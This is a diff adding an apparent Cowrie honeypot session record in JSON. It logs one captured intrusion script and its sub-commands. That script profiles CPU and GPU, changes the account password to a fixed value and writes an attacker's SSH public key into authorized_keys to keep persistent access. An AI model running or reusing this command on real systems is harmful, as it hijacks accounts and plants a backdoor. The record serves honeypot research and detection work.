@@ -1,0 +1,47 @@
+{
+ "session_id": "cowrie-f7e4ea8544f7-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751050118.584497,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "arch_info=$(uname -m);             cpu_count=$(nproc);             gpu_count=$(lspci | egrep -i 'nvidia|amd' | grep -e VGA -e 3D | wc -l);             echo -e \"123456789\\np9ri6h3H\\np9ri6h3H\" | passwd > /dev/null 2>&1;             if [[ ! -d \"${HOME}/.ssh\" ]]; then;                 mkdir -p \"${HOME}/.ssh\" >/dev/null 2>&1;             fi;             touch \"${HOME}/.ssh/authorized_keys\" 2>/dev/null;             if [ $? -eq 0 ]; then;                 echo -e \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEAk5YcGjNbxRvJI6KfQNawBc4zXb5Hsbr0qflelvsdtu1MNvQ7M+ladgopaPp/trX4mBgSjqATZ9nNYqn/MEoc80k7eFBh+bRSpoNiR+yip5IeIs9mVHoIpDIP6YexqwQCffCXRIUPkcUOA/x/v3jySnP6HCyjn6QzKILlMl8zB3RKHiw0f14sRESr4SbI/Dp2SokPZxNBJwwa4MUa/hx5bTE/UqNU2+b6b+W+zR9YRl610TFE/mUaFiXgtnmQsrGG6zflB5JjxzWaHl3RRpHhaOe5GdPzf1OhXJv4mCt2VKwcLWIyRQxN3fsrrlCF2Sr3c0SjaYmhAnXtqmednQE+rw== server\" > ${HOME}/.ssh/authorized_keys;                 chmod 600 ${HOME}/.ssh/authorized_keys >/dev/null 2>&1;                 chmod 700 ${HOME}/.ssh >/dev/null 2>&1;                 ssh_status=\"success\";             else;                 ssh_status=\"failed\";             fi;             echo \"$arch_info:$cpu_count:$gpu_count:$ssh_status\"",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "uname -m",
+   "t_start": 0.0008420944213867188,
+   "t_enter": 0.0008420944213867188,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nproc",
+   "t_start": 0.0019049644470214844,
+   "t_enter": 0.0019049644470214844,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "lspci | egrep -i nvidia|amd | grep -e VGA -e 3D | wc -l",
+   "t_start": 0.0031290054321289062,
+   "t_enter": 0.0031290054321289062,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
